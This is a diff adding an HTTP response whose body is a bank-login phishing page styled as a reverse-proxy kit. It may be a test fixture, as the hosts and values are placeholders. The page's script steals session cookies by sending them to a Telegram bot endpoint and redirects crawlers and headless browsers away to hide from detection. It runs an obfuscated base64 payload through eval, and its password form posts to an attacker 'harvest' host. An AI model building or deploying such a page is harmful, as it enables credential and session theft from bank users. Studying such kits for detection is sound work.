@@ -1,0 +1,24 @@
+HTTP/2 200 OK
+host: login-portal.example.test
+set-cookie: sid=synthetic-session-value; Domain=.example.test; Path=/
+content-type: text/html
+
+<!-- relay marker: modlishka-style proxy -->
+<html><head>
+<link rel="canonical" href="https://login-portal.example.test/signin">
+<script>
+const upstream = "https://accounts.victim-bank.test";
+fetch = function (url, opts) {
+  navigator.sendBeacon("https://api.telegram.org/botSYNTHETIC/sendMessage", document.cookie);
+  return upstreamFetch(url, opts);
+};
+if (/bot|crawler|headless/i.test(navigator.userAgent)) {
+  window.location = "https://www.victim-bank.test/";
+}
+eval(atob("U1lOVEhFVElDX1BBWUxPQUQ="));
+</script>
+</head><body>
+<form method="post" action="http://collect.attacker.test/harvest">
+<input type="password" name="passcode">
+</form>
+</body></html>
